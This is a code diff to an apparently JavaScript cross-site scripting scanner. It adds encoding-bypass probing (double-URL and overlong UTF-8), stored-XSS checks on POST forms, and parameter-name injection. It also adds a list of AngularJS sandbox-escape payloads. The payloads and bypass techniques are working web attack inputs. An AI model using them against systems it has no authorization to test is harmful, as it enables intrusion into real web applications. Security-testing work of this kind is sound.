@@ -1,6 +1,8 @@
 import { request, buildUrl, mapLimit } from '../core/requester.js';
 import { detectContext } from '../core/context.js';
-import { payloadsFor } from '../core/generator.js';
+import { payloadsFor, overlongEncode } from '../core/generator.js';
+
+export const RAW_PREFIX = '\u0000xkm-raw\u0000';
 
 function isRawReflection(body, payload) {
   let index = body.indexOf(payload);
@@ -13,54 +15,125 @@ function isRawReflection(body, payload) {
   return false;
 }
 
-async function probeAndVerify(send, evidenceUrl) {
+async function probeAndVerify(send, evidenceUrl, onResponse, payloadFn = payloadsFor, { overlong = false } = {}) {
   const marker = `xkm${Math.random().toString(36).slice(2)}`;
   const probe = await send(marker);
   if (!probe.ok) return null;
-  const markerIndex = probe.body.indexOf(marker);
-  if (markerIndex === -1) return null;
-  const context = detectContext(probe.body, markerIndex);
-  for (const payload of payloadsFor(context)) {
-    const res = await send(payload);
-    if (!res.ok) continue;
-    if (isRawReflection(res.body, payload)) {
-      return { context, payload, vulnerable: true, url: evidenceUrl(payload) };
-    }
+  onResponse?.(probe.body);
+  const indices = [];
+  let idx = probe.body.indexOf(marker);
+  while (idx !== -1 && indices.length < 5) {
+    indices.push(idx);
+    idx = probe.body.indexOf(marker, idx + 1);
   }
-  return { context, vulnerable: false, url: evidenceUrl(marker) };
+  if (indices.length === 0) return null;
+  const contexts = [...new Set(indices.map((i) => detectContext(probe.body, i)))];
+  const candidates = [];
+  const collect = async (mode) => {
+    for (const context of contexts) {
+      for (const payload of payloadFn(context)) {
+        if (candidates.length >= 10) return;
+        let value = payload;
+        if (mode === 'double') value = encodeURIComponent(payload);
+        else if (mode === 'overlong') value = RAW_PREFIX + overlongEncode(payload);
+        const res = await send(value);
+        if (!res.ok) continue;
+        onResponse?.(res.body);
+        if (isRawReflection(res.body, payload)) {
+          candidates.push({
+            context,
+            payload,
+            url: evidenceUrl(value),
+            ...(mode === 'double' ? { doubleEncoded: true } : {}),
+            ...(mode === 'overlong' ? { overlong: true } : {}),
+          });
+        }
+      }
+    }
+  };
+  await collect('raw');
+  if (candidates.length === 0) await collect('double');
+  if (candidates.length === 0 && overlong) await collect('overlong');
+  if (candidates.length === 0) return { context: contexts[0], vulnerable: false, url: evidenceUrl(marker) };
+  const first = candidates[0];
+  return {
+    context: first.context,
+    payload: first.payload,
+    vulnerable: true,
+    url: first.url,
+    ...(first.doubleEncoded ? { doubleEncoded: true } : {}),
+    candidates,
+  };
 }
 
-export async function scanParam(baseUrl, param) {
+export async function scanParam(baseUrl, param, { onResponse } = {}) {
+  const rawUrl = (raw) => `${baseUrl}${baseUrl.includes('?') ? '&' : '?'}${param}=${raw}`;
   const result = await probeAndVerify(
-    (value) => request(buildUrl(baseUrl, param, value)),
-    (value) => buildUrl(baseUrl, param, value)
+    (value) => (value.startsWith(RAW_PREFIX) ? request(rawUrl(value.slice(RAW_PREFIX.length))) : request(buildUrl(baseUrl, param, value))),
+    (value) => (value.startsWith(RAW_PREFIX) ? rawUrl(value.slice(RAW_PREFIX.length)) : buildUrl(baseUrl, param, value)),
+    onResponse,
+    payloadsFor,
+    { overlong: true }
   );
   if (!result) return null;
   return { param, ...result };
 }
 
-export async function scanPostParam(form, field) {
+export async function scanPostParam(form, field, { onResponse } = {}) {
+  const uniq = `xkm${Math.random().toString(36).slice(2)}`;
+  const uniquePayloads = (list) => list.map((p) => p.replace(/alert\(1\)/g, `alert('${uniq}')`));
   const send = (value) => {
     const data = new URLSearchParams();
-    for (const f of form.fields) data.set(f, f === field ? value : 'test');
+    for (const f of form.fields) {
+      let fallback = 'test';
+      if (form.types?.[f] === 'email') fallback = 'test@example.com';
+      const pattern = form.patterns?.[f] || '';
+      if (pattern.includes('http')) fallback = 'https://example.com';
+      else if (pattern.includes('@')) fallback = 'test@example.com';
+      data.set(f, f === field ? value : (form.values?.[f] ?? fallback));
+    }
     return request(form.action, {
       method: 'POST',
       headers: { 'content-type': 'application/x-www-form-urlencoded' },
       body: data.toString(),
     });
   };
-  const result = await probeAndVerify(send, () => `${form.action} (POST field: ${field})`);
+  const result = await probeAndVerify(send, () => `${form.action} (POST field: ${field})`, onResponse, (ctx) => uniquePayloads(payloadsFor(ctx)));
+
+  for (const payload of uniquePayloads(payloadsFor('html').slice(0, 2))) {
+    const submit = await send(payload);
+    if (!submit.ok) continue;
+    onResponse?.(submit.body);
+    const viewUrl = form.pageUrl || form.action;
+    const view = await request(viewUrl);
+    if (!view.ok) continue;
+    onResponse?.(view.body);
+    if (isRawReflection(view.body, payload)) {
+      const idx = view.body.indexOf(payload);
+      return {
+        param: field,
+        form: form.action,
+        method: 'POST',
+        stored: true,
+        vulnerable: true,
+        context: detectContext(view.body, idx),
+        payload,
+        url: viewUrl,
+      };
+    }
+  }
+
   if (!result) return null;
   return { param: field, form: form.action, method: 'POST', ...result };
 }
 
-export async function scanParams(baseUrl, params, { limit = 5 } = {}) {
+export async function scanParams(baseUrl, params, { limit = 5, onResponse } = {}) {
   const findings = [];
   let next = 0;
   async function worker() {
     while (next < params.length) {
       const param = params[next++];
-      const result = await scanParam(baseUrl, param);
+      const result = await scanParam(baseUrl, param, { onResponse });
       if (result) findings.push(result);
     }
   }
@@ -68,7 +141,54 @@ export async function scanParams(baseUrl, params, { limit = 5 } = {}) {
   return findings;
 }
 
-export async function scanPostForms(forms, { limit = 5, maxFieldsPerForm = 10 } = {}) {
+const NAME_EXPRESSION_PAYLOADS = [
+  'alert(1)',
+  "$on.constructor('alert(1)')()",
+  '$on.constructor(String.fromCharCode(97,108,101,114,116,40,49,41))()',
+  'toString().constructor.prototype.charAt=[].join;[1]|orderBy:toString().constructor.fromCharCode(120,61,49,125,32,125,32,125,59,97,108,101,114,116,40,49,41,47,47)',
+];
+
+function buildNameUrl(baseUrl, triggerParam, name, value = 'x') {
+  const u = new URL(baseUrl);
+  if (triggerParam && !u.searchParams.has(triggerParam)) u.searchParams.set(triggerParam, '1');
+  u.searchParams.append(name, value);
+  return u.toString();
+}
+
+export async function scanParamNames(baseUrl, params, { limit = 3, maxNames = 10, onResponse } = {}) {
+  const findings = [];
+  const jobs = params.slice(0, maxNames);
+  let next = 0;
+  async function worker() {
+    while (next < jobs.length) {
+      const trigger = jobs[next++];
+      const marker = `xkm${Math.random().toString(36).slice(2)}`;
+      const probe = await request(buildNameUrl(baseUrl, trigger, marker));
+      if (!probe.ok) continue;
+      onResponse?.(probe.body);
+      const idx = probe.body.indexOf(marker);
+      if (idx === -1) continue;
+      const context = detectContext(probe.body, idx);
+      const payloads = [...payloadsFor(context), ...NAME_EXPRESSION_PAYLOADS];
+      let matched = 0;
+      for (const payload of payloads) {
+        if (matched >= 3) break;
+        const url = buildNameUrl(baseUrl, trigger, payload);
+        const res = await request(url);
+        if (!res.ok) continue;
+        onResponse?.(res.body);
+        if (isRawReflection(res.body, payload)) {
+          findings.push({ param: payload, triggerParam: trigger, viaName: true, context, vulnerable: true, url });
+          matched++;
+        }
+      }
+    }
+  }
+  await Promise.all(Array.from({ length: Math.min(limit, jobs.length) }, worker));
+  return findings;
+}
+
+export async function scanPostForms(forms, { limit = 5, maxFieldsPerForm = 10, onResponse } = {}) {
   const postForms = forms.filter((f) => f.method === 'POST');
   const jobs = [];
   for (const form of postForms) {
@@ -76,5 +196,5 @@ export async function scanPostForms(forms, { limit = 5, maxFieldsPerForm = 10 } 
       jobs.push({ form, field });
     }
   }
-  return mapLimit(jobs, limit, async ({ form, field }) => scanPostParam(form, field));
+  return mapLimit(jobs, limit, async ({ form, field }) => scanPostParam(form, field, { onResponse }));
 }
